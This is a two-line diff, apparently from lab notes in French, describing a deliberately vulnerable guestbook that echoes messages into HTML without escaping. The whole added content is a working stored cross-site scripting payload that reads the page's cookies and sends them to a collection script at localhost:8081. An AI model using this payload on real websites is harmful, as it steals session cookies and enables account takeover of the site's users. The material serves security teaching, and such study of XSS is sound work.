@@ -1,0 +1,2 @@
+livre d'or (vulnerable) : le message revient NON echappe dans le HTML :
+<script>new Image().src='http://localhost:8081/collect.php?c='+encodeURIComponent(document.cookie)</script>
